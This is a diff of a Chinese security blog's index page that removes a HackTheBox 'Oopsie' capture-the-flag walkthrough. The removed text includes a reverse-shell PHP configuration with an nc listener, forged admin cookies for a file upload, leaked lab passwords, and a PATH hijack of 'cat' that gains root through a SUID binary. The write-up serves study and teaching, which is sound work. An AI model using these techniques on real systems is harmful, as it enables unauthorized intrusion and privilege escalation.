@@ -284,7 +284,7 @@ mjx-container[display="true"] + br {
   <nav class="site-state">
       <div class="site-state-item site-state-posts">
         <a href="/archives/">
-          <span class="site-state-item-count">104</span>
+          <span class="site-state-item-count">103</span>
           <span class="site-state-item-name">日志</span>
         </a>
       </div>
@@ -295,7 +295,7 @@ mjx-container[display="true"] + br {
       </div>
       <div class="site-state-item site-state-tags">
           <a href="/tags/">
-        <span class="site-state-item-count">53</span>
+        <span class="site-state-item-count">52</span>
         <span class="site-state-item-name">标签</span></a>
       </div>
   </nav>
@@ -320,111 +320,6 @@ mjx-container[display="true"] + br {
     </div>
 
     <div class="main-inner index posts-expand">
-
-    
-
-
-<div class="post-block">
-  
-  
-
-  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
-    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/05/17/Hackthebox-StartingPoint-Tier2-Oopsie/">
-
-    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
-      <meta itemprop="image" content="/uploads/kehan.jpg">
-      <meta itemprop="name" content="Aono">
-    </span>
-
-    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
-      <meta itemprop="name" content="Aono Note">
-      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
-    </span>
-
-    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
-      <meta itemprop="name" content=" | Aono Note">
-      <meta itemprop="description" content="">
-    </span>
-      <header class="post-header">
-        <h2 class="post-title" itemprop="name headline">
-          <a href="/2026/05/17/Hackthebox-StartingPoint-Tier2-Oopsie/" class="post-title-link" itemprop="url">Hackthebox-StartingPoint-Tier2-Oopsie</a>
-        </h2>
-
-        <div class="post-meta-container">
-          <div class="post-meta">
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar"></i>
-      </span>
-      <span class="post-meta-item-text">发表于</span>
-      
-
-      <time title="创建时间：2026-05-17 20:45:28 / 修改时间：22:04:31" itemprop="dateCreated datePublished" datetime="2026-05-17T20:45:28+08:00">2026-05-17</time>
-    </span>
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-folder"></i>
-      </span>
-      <span class="post-meta-item-text">分类于</span>
-        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
-          <a href="/categories/HTB/" itemprop="url" rel="index"><span itemprop="name">HTB</span></a>
-        </span>
-    </span>
-
-  
-</div>
-
-        </div>
-      </header>
-
-    
-    
-    
-    <div class="post-body" itemprop="articleBody">
-          <h2 id="问题"><a href="#问题" class="headerlink" title="问题"></a>问题</h2><p>With what kind of tool can intercept web traffic? Proxy</p>
-<p>What is the path to the directory on the webserver that returns a login page? /cdn-cgi/login</p>
-<p>What can be modified in Firefox to get access to the upload page? cookie</p>
-<p>What is the access ID of the admin user? 34322</p>
-<p>On uploading a file, what directory does that file appear in on the server? /uploads</p>
-<p>What is the file that contains the password that is shared with the robert user? db.php</p>
-<p>What executible is run with the option “-group bugtracker” to identify all files owned by the bugtracker group? find</p>
-<p>Regardless of which user starts running the bugtracker executable, what’s user privileges will use to run? root</p>
-<p>What SUID stands for? Set owner User ID</p>
-<p>What is the name of the executable being called in an insecure manner? cat</p>
-<h2 id="知识点"><a href="#知识点" class="headerlink" title="知识点"></a>知识点</h2><p>当拿到user shell后，可以收集信息，找到其他可登录用户，查看用户当前的用户组，看当前用户所属的组下是否有SUID的文件，可以用来提权。以该目标为例，找到了rebort这个用户为例，在db.php下找到了该用户和密码，然后发现该用户属于bugtracker组，然后找到了这个组下有一个setuid文件可以用来提权。</p>
-<p>通常称为 SUID（设置所有者用户 ID），这种特殊的权限设置只有一个功能：无论执行命令的用户是谁，带有 SUID 的文件始终以文件所有者的身份执行。如果文件所有者没有执行权限，则此处使用大写字母 S。在本例中，二进制文件“bugtracker”的所有者是 root 用户，由于它设置了 SUID，我们可以以 root 用户身份执行它。</p>
-<p>SUID Set owner User ID</p>
-<h2 id="详细记录"><a href="#详细记录" class="headerlink" title="详细记录"></a>详细记录</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> nmap -p- --min-rate 5000 10.129.95.191</span><br><span class="line">[<span class="built_in">sudo</span>] password <span class="keyword">for</span> zyu:</span><br><span class="line">Starting Nmap 7.95 ( https://nmap.org ) at 2026-05-15 19:36 EDT</span><br><span class="line">Nmap scan report <span class="keyword">for</span> 10.129.95.191</span><br><span class="line">Host is up (0.41s latency).</span><br><span class="line">Not shown: 65533 closed tcp ports (reset)</span><br><span class="line">PORT   STATE SERVICE</span><br><span class="line">22/tcp open  ssh</span><br><span class="line">80/tcp open  http</span><br><span class="line"></span><br><span class="line"> <span class="built_in">sudo</span> nmap -p 22,80 -sCV 10.129.95.191</span><br><span class="line">Starting Nmap 7.95 ( https://nmap.org ) at 2026-05-15 19:39 EDT</span><br><span class="line">Nmap scan report <span class="keyword">for</span> 10.129.95.191</span><br><span class="line">Host is up (0.24s latency).</span><br><span class="line"></span><br><span class="line">PORT   STATE SERVICE VERSION</span><br><span class="line">22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)</span><br><span class="line">| ssh-hostkey:</span><br><span class="line">|   2048 61:e4:3f:d4:1e:e2:b2:f1:0d:3c:ed:36:28:36:67:c7 (RSA)</span><br><span class="line">|   256 24:1d:a4:17:d4:e3:2a:9c:90:5c:30:58:8f:60:77:8d (ECDSA)</span><br><span class="line">|_  256 78:03:0e:b4:a1:af:e5:c2:f9:8d:29:05:3e:29:c9:f2 (ED25519)</span><br><span class="line">80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))</span><br><span class="line">|_http-title: Welcome</span><br><span class="line">|_http-server-header: Apache/2.4.29 (Ubuntu)</span><br><span class="line">Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</span><br><span class="line"></span><br><span class="line">gobuster <span class="built_in">dir</span> -url http://10.129.95.191/ -w usr/share/wordlists/dirbuster/directory-list-2.3-small.txt -x php</span><br><span class="line"></span><br><span class="line">gobuster <span class="built_in">dir</span> -url http://10.129.95.191/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt -x php</span><br><span class="line">===============================================================</span><br><span class="line">Gobuster v3.8.2</span><br><span class="line">by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)</span><br><span class="line">===============================================================</span><br><span class="line">[+] Url:                     http://10.129.95.191/</span><br><span class="line">[+] Method:                  GET</span><br><span class="line">[+] Threads:                 10</span><br><span class="line">[+] Wordlist:                /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt</span><br><span class="line">[+] Negative Status codes:   404</span><br><span class="line">[+] User Agent:              gobuster/3.8.2</span><br><span class="line">[+] Extensions:              php</span><br><span class="line">[+] Timeout:                 10s</span><br><span class="line">===============================================================</span><br><span class="line">Starting gobuster <span class="keyword">in</span> directory enumeration mode</span><br><span class="line">===============================================================</span><br><span class="line">index.php            (Status: 200) [Size: 10932]</span><br><span class="line">images               (Status: 301) [Size: 315] [--&gt; http://10.129.95.191/images/]</span><br><span class="line">themes               (Status: 301) [Size: 315] [--&gt; http://10.129.95.191/themes/]</span><br><span class="line">uploads              (Status: 301) [Size: 316] [--&gt; http://10.129.95.191/uploads/]</span><br><span class="line">css                  (Status: 301) [Size: 312] [--&gt; http://10.129.95.191/css/]</span><br><span class="line">js                   (Status: 301) [Size: 311] [--&gt; http://10.129.95.191/js/]</span><br><span class="line">Progress: 2660 / 175326 (1.52%)</span><br><span class="line"></span><br><span class="line">ip route get 10.129.95.191</span><br><span class="line">10.129.95.191 via 10.10.16.1 dev tun1 src 10.10.17.43 uid 1000</span><br><span class="line">    cache</span><br><span class="line"></span><br><span class="line"><span class="variable">$ip</span> = <span class="string">&#x27;10.10.17.43&#x27;</span>;  // CHANGE THIS</span><br><span class="line"><span class="variable">$port</span> = 1234;       // CHANGE THIS</span><br><span class="line"><span class="variable">$chunk_size</span> = 1400;</span><br><span class="line"><span class="variable">$write_a</span> = null;</span><br><span class="line"><span class="variable">$error_a</span> = null;</span><br><span class="line"><span class="variable">$shell</span> = <span class="string">&#x27;uname -a; w; id; /bin/sh -i&#x27;</span>;</span><br><span class="line"></span><br><span class="line">nc -nvlp 1234</span><br><span class="line"></span><br><span class="line">POST /cdn-cgi/login/admin.php?content=uploads&amp;action=upload HTTP/1.1</span><br><span class="line"></span><br><span class="line">Host: 10.129.134.99</span><br><span class="line"></span><br><span class="line">User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0</span><br><span class="line"></span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8</span><br><span class="line"></span><br><span class="line">Accept-Language: en-US,en;q=0.5</span><br><span class="line"></span><br><span class="line">Accept-Encoding: gzip, deflate, br</span><br><span class="line"></span><br><span class="line">Content-Type: multipart/form-data; boundary=---------------------------8283147031376903077732800488</span><br><span class="line"></span><br><span class="line">Content-Length: 5833</span><br><span class="line"></span><br><span class="line">Origin: http://10.129.134.99</span><br><span class="line"></span><br><span class="line">Connection: keep-alive</span><br><span class="line"></span><br><span class="line">Referer: http://10.129.134.99/cdn-cgi/login/admin.php?content=uploads</span><br><span class="line"></span><br><span class="line">Cookie: user=2233; role=guest</span><br><span class="line"></span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line"></span><br><span class="line">Priority: u=0, i</span><br><span class="line"></span><br><span class="line">修改cookie：Cookie: user=34322; role=admin</span><br><span class="line"></span><br><span class="line">The file shell.php has been uploaded.修改成管理员cookie才能成功上传。</span><br><span class="line">包括最后触发反弹shell的数据包也需要修改cookie：</span><br><span class="line">GET /uploads/shell.php HTTP/1.1</span><br><span class="line"></span><br><span class="line">Host: 10.129.134.99</span><br><span class="line"></span><br><span class="line">User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0</span><br><span class="line"></span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8</span><br><span class="line"></span><br><span class="line">Accept-Language: en-US,en;q=0.5</span><br><span class="line"></span><br><span class="line">Accept-Encoding: gzip, deflate, br</span><br><span class="line"></span><br><span class="line">Connection: keep-alive</span><br><span class="line"></span><br><span class="line">Cookie: user=34322; role=admin</span><br><span class="line"></span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line"></span><br><span class="line">Priority: u=0, i</span><br><span class="line">升级shell：python3 -c <span class="string">&#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br></pre></td></tr></table></figure>
-<p>拿到shell后就不知道要去干什么了，应该是找对应网站的薄弱点，找一下当时发现的网站目录看看能否发现什么敏感的信息：</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> /var/www/html/</span><br><span class="line"><span class="built_in">cd</span> cdn-cgi/login</span><br><span class="line"><span class="comment"># 查找当前目录下的明文密码</span></span><br><span class="line"><span class="built_in">cat</span> * | grep -i passw*</span><br><span class="line"></span><br><span class="line"><span class="built_in">cat</span> * | grep -i passw*</span><br><span class="line"><span class="keyword">if</span>(<span class="variable">$_POST</span>[<span class="string">&quot;username&quot;</span>]===<span class="string">&quot;admin&quot;</span> &amp;&amp; <span class="variable">$_POST</span>[<span class="string">&quot;password&quot;</span>]===<span class="string">&quot;MEGACORP_4dm1n!!&quot;</span>)</span><br><span class="line">&lt;input <span class="built_in">type</span>=<span class="string">&quot;password&quot;</span> name=<span class="string">&quot;password&quot;</span> placeholder=<span class="string">&quot;Password&quot;</span> /&gt;</span><br><span class="line"></span><br><span class="line">grep -i <span class="string">&quot;passw&quot;</span> *</span><br><span class="line">index.php:<span class="keyword">if</span>(<span class="variable">$_POST</span>[<span class="string">&quot;username&quot;</span>]===<span class="string">&quot;admin&quot;</span> &amp;&amp; <span class="variable">$_POST</span>[<span class="string">&quot;password&quot;</span>]===<span class="string">&quot;MEGACORP_4dm1n!!&quot;</span>)</span><br><span class="line">index.php:&lt;input <span class="built_in">type</span>=<span class="string">&quot;password&quot;</span> name=<span class="string">&quot;password&quot;</span> placeholder=<span class="string">&quot;Password&quot;</span> /&gt;</span><br><span class="line"><span class="built_in">cat</span> db.php</span><br><span class="line">&lt;?php</span><br><span class="line"><span class="variable">$conn</span> = mysqli_connect(<span class="string">&#x27;localhost&#x27;</span>,<span class="string">&#x27;robert&#x27;</span>,<span class="string">&#x27;M3g4C0rpUs3r!&#x27;</span>,<span class="string">&#x27;garage&#x27;</span>);</span><br><span class="line">?&gt;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-<p>找到admin账号密码是MEGACORP_4dm1n!!</p>
-<p>找到robert的密码是M3g4C0rpUs3r!</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line">www-data@oopsie:/var/www/html/cdn-cgi/login$ su robert</span><br><span class="line">su robert</span><br><span class="line">Password: M3g4C0rpUs3r!</span><br><span class="line"></span><br><span class="line">robert@oopsie:/var/www/html/cdn-cgi/login$</span><br><span class="line"></span><br><span class="line"><span class="built_in">id</span></span><br><span class="line">uid=1000(robert) gid=1000(robert) <span class="built_in">groups</span>=1000(robert),1001(bugtracker)</span><br><span class="line"></span><br><span class="line">find / -group bugtracker 2&gt;/dev/null</span><br><span class="line"></span><br><span class="line">&lt;cdn-cgi/login$ find / -group bugtracker 2&gt;/dev/null</span><br><span class="line">/usr/bin/bugtracker</span><br><span class="line"></span><br><span class="line"><span class="built_in">ls</span> -la /usr/bin/bugtracker &amp;&amp; file /usr/bin/bugtracker</span><br><span class="line"></span><br><span class="line">robert@oopsie:/var/www/html/cdn-cgi/login$ <span class="built_in">ls</span> -la /usr/bin/bugtracker &amp;&amp; file /usr/bin/bugtracker</span><br><span class="line">&lt;-la /usr/bin/bugtracker &amp;&amp; file /usr/bin/bugtracker</span><br><span class="line">-rwsr-xr-- 1 root bugtracker 8792 Jan 25  2020 /usr/bin/bugtracker</span><br><span class="line">/usr/bin/bugtracker: setuid ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/l, <span class="keyword">for</span> GNU/Linux 3.2.0, BuildID[sha1]=b87543421344c400a95cbbe34bbc885698b52b8d, not stripped</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-<p>具有SUID权限，运行bugtracker程序查看，正常是查找bug的，当输入一个不存在的id编号时，会报错，无法cat文件：</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br></pre></td><td class="code"><pre><span class="line">robert@oopsie:~$ /usr/bin/bugtracker</span><br><span class="line">/usr/bin/bugtracker</span><br><span class="line"></span><br><span class="line">------------------</span><br><span class="line">: EV Bug Tracker :</span><br><span class="line">------------------</span><br><span class="line"></span><br><span class="line">Provide Bug ID: 1</span><br><span class="line">1</span><br><span class="line">---------------</span><br><span class="line"></span><br><span class="line">Binary package hint: ev-engine-lib</span><br><span class="line"></span><br><span class="line">Version: 3.3.3-1</span><br><span class="line"></span><br><span class="line">Reproduce:</span><br><span class="line">When loading library <span class="keyword">in</span> firmware it seems to be crashed</span><br><span class="line"></span><br><span class="line">What you expected to happen:</span><br><span class="line">Synchronized browsing to be enabled since it is enabled <span class="keyword">for</span> that site.</span><br><span class="line"></span><br><span class="line">What happened instead:</span><br><span class="line">Synchronized browsing is disabled. Even choosing VIEW &gt; SYNCHRONIZED BROWSING from menu does not stay enabled between connects.</span><br><span class="line"></span><br><span class="line">robert@oopsie:~$ /usr/bin/bugtracker</span><br><span class="line">/usr/bin/bugtracker</span><br><span class="line"></span><br><span class="line">------------------</span><br><span class="line">: EV Bug Tracker :</span><br><span class="line">------------------</span><br><span class="line"></span><br><span class="line">Provide Bug ID: 4865as7fda</span><br><span class="line">4865as7fda</span><br><span class="line">---------------</span><br><span class="line"></span><br><span class="line"><span class="built_in">cat</span>: /root/reports/4865as7fda: No such file or directory</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-<p>所以只需要劫持cat就可以实现提权了。</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> /tmp</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;/bin/sh&quot;</span> &gt; <span class="built_in">cat</span></span><br><span class="line"><span class="built_in">chmod</span> +x <span class="built_in">cat</span></span><br><span class="line"><span class="built_in">export</span> PATH=/tmp:<span class="variable">$PATH</span></span><br><span class="line"><span class="built_in">echo</span> <span class="variable">$PATH</span></span><br><span class="line"><span class="built_in">head</span> root.txt</span><br></pre></td></tr></table></figure>
-<p>记录</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><span class="line">robert@oopsie:~$ <span class="built_in">cd</span> /tmp</span><br><span class="line"><span class="built_in">cd</span> /tmp</span><br><span class="line">robert@oopsie:/tmp$ <span class="built_in">echo</span> <span class="string">&quot;/bin/sh&quot;</span> &gt; <span class="built_in">cat</span></span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;/bin/sh&quot;</span> &gt; <span class="built_in">cat</span></span><br><span class="line">robert@oopsie:/tmp$ <span class="built_in">chmod</span> +x <span class="built_in">cat</span></span><br><span class="line"><span class="built_in">chmod</span> +x <span class="built_in">cat</span></span><br><span class="line">robert@oopsie:/tmp$ <span class="built_in">export</span> PATH=/tmp:<span class="variable">$PATH</span></span><br><span class="line"><span class="built_in">export</span> PATH=/tmp:<span class="variable">$PATH</span></span><br><span class="line">robert@oopsie:/tmp$ <span class="built_in">echo</span> <span class="variable">$PATH</span></span><br><span class="line"><span class="built_in">echo</span> <span class="variable">$PATH</span></span><br><span class="line">/tmp:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games</span><br><span class="line">/usr/bin/bugtracker</span><br><span class="line"></span><br><span class="line">------------------</span><br><span class="line">: EV Bug Tracker :</span><br><span class="line">------------------</span><br><span class="line"></span><br><span class="line">Provide Bug ID: ewhfuih1234</span><br><span class="line">ewhfuih1234</span><br><span class="line">---------------</span><br><span class="line"></span><br><span class="line"><span class="comment"># id</span></span><br><span class="line"><span class="built_in">id</span></span><br><span class="line">uid=0(root) gid=1000(robert) <span class="built_in">groups</span>=1000(robert),1001(bugtracker)</span><br><span class="line"></span><br><span class="line"><span class="built_in">cd</span> /root</span><br><span class="line"><span class="comment"># ls</span></span><br><span class="line"><span class="built_in">ls</span></span><br><span class="line">reports  root.txt</span><br><span class="line"><span class="built_in">head</span> root.txt</span><br></pre></td></tr></table></figure>
-<p>关于strace </p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br></pre></td><td class="code"><pre><span class="line">robert@oopsie:/tmp$ strace /usr/bin/bugtracker</span><br><span class="line">strace /usr/bin/bugtracker</span><br><span class="line">execve(<span class="string">&quot;/usr/bin/bugtracker&quot;</span>, [<span class="string">&quot;/usr/bin/bugtracker&quot;</span>], 0x7ffc91905a80 /* 24 vars */) = 0</span><br><span class="line">access(<span class="string">&quot;/etc/suid-debug&quot;</span>, F_OK)         = -1 ENOENT (No such file or directory)</span><br><span class="line">brk(NULL)                               = 0x557e55b64000</span><br><span class="line">fcntl(0, F_GETFD)                       = 0</span><br><span class="line">fcntl(1, F_GETFD)                       = 0</span><br><span class="line">fcntl(2, F_GETFD)                       = 0</span><br><span class="line">access(<span class="string">&quot;/etc/suid-debug&quot;</span>, F_OK)         = -1 ENOENT (No such file or directory)</span><br><span class="line">access(<span class="string">&quot;/etc/ld.so.nohwcap&quot;</span>, F_OK)      = -1 ENOENT (No such file or directory)</span><br><span class="line">access(<span class="string">&quot;/etc/ld.so.preload&quot;</span>, R_OK)      = -1 ENOENT (No such file or directory)</span><br><span class="line">openat(AT_FDCWD, <span class="string">&quot;/etc/ld.so.cache&quot;</span>, O_RDONLY|O_CLOEXEC) = 3</span><br><span class="line">fstat(3, &#123;st_mode=S_IFREG|0644, st_size=36386, ...&#125;) = 0</span><br><span class="line">mmap(NULL, 36386, PROT_READ, MAP_PRIVATE, 3, 0) = 0x7f0753153000</span><br><span class="line">close(3)                                = 0</span><br><span class="line">access(<span class="string">&quot;/etc/ld.so.nohwcap&quot;</span>, F_OK)      = -1 ENOENT (No such file or directory)</span><br><span class="line">openat(AT_FDCWD, <span class="string">&quot;/lib/x86_64-linux-gnu/libc.so.6&quot;</span>, O_RDONLY|O_CLOEXEC) = 3</span><br><span class="line"><span class="built_in">read</span>(3, <span class="string">&quot;\177ELF\2\1\1\3\0\0\0\0\0\0\0\0\3\0&gt;\0\1\0\0\0\260\34\2\0\0\0\0\0&quot;</span>..., 832) = 832</span><br><span class="line">fstat(3, &#123;st_mode=S_IFREG|0755, st_size=2030544, ...&#125;) = 0</span><br><span class="line">mmap(NULL, 8192, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0) = 0x7f0753151000</span><br><span class="line">mmap(NULL, 4131552, PROT_READ|PROT_EXEC, MAP_PRIVATE|MAP_DENYWRITE, 3, 0) = 0x7f0752b44000</span><br><span class="line">mprotect(0x7f0752d2b000, 2097152, PROT_NONE) = 0</span><br><span class="line">mmap(0x7f0752f2b000, 24576, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_FIXED|MAP_DENYWRITE, 3, 0x1e7000) = 0x7f0752f2b000</span><br><span class="line">mmap(0x7f0752f31000, 15072, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_FIXED|MAP_ANONYMOUS, -1, 0) = 0x7f0752f31000</span><br><span class="line">close(3)                                = 0</span><br><span class="line">arch_prctl(ARCH_SET_FS, 0x7f0753152500) = 0</span><br><span class="line">mprotect(0x7f0752f2b000, 16384, PROT_READ) = 0</span><br><span class="line">mprotect(0x557e54d1b000, 4096, PROT_READ) = 0</span><br><span class="line">mprotect(0x7f075315c000, 4096, PROT_READ) = 0</span><br><span class="line">munmap(0x7f0753153000, 36386)           = 0</span><br><span class="line">fstat(1, &#123;st_mode=S_IFCHR|0620, st_rdev=makedev(136, 0), ...&#125;) = 0</span><br><span class="line">brk(NULL)                               = 0x557e55b64000</span><br><span class="line">brk(0x557e55b85000)                     = 0x557e55b85000</span><br><span class="line">write(1, <span class="string">&quot;\n&quot;</span>, 1</span><br><span class="line">)                       = 1</span><br><span class="line">write(1, <span class="string">&quot;------------------\n&quot;</span>, 19------------------</span><br><span class="line">)    = 19</span><br><span class="line">write(1, <span class="string">&quot;: EV Bug Tracker :\n&quot;</span>, 19: EV Bug Tracker :</span><br><span class="line">)    = 19</span><br><span class="line">write(1, <span class="string">&quot;------------------\n&quot;</span>, 19------------------</span><br><span class="line">)    = 19</span><br><span class="line">write(1, <span class="string">&quot;\n&quot;</span>, 1</span><br><span class="line">)                       = 1</span><br><span class="line">fstat(0, &#123;st_mode=S_IFCHR|0620, st_rdev=makedev(136, 0), ...&#125;) = 0</span><br><span class="line">write(1, <span class="string">&quot;Provide Bug ID: &quot;</span>, 16Provide Bug ID: )        = 16</span><br><span class="line"><span class="built_in">read</span>(0,</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-      
-    </div>
-
-    
-    
-    
-
-    <footer class="post-footer">
-        <div class="post-eof"></div>
-      
-    </footer>
-  </article>
-</div>
-
-
-
 
     
 
@@ -2862,6 +2757,153 @@ mjx-container[display="true"] + br {
 <li>若<strong>未被感染</strong>：安装免疫工具、补丁加固，并<strong>阻断445端口网络通信</strong>。</li>
 </ul>
 </li>
+</ul>
+
+      
+    </div>
+
+    
+    
+    
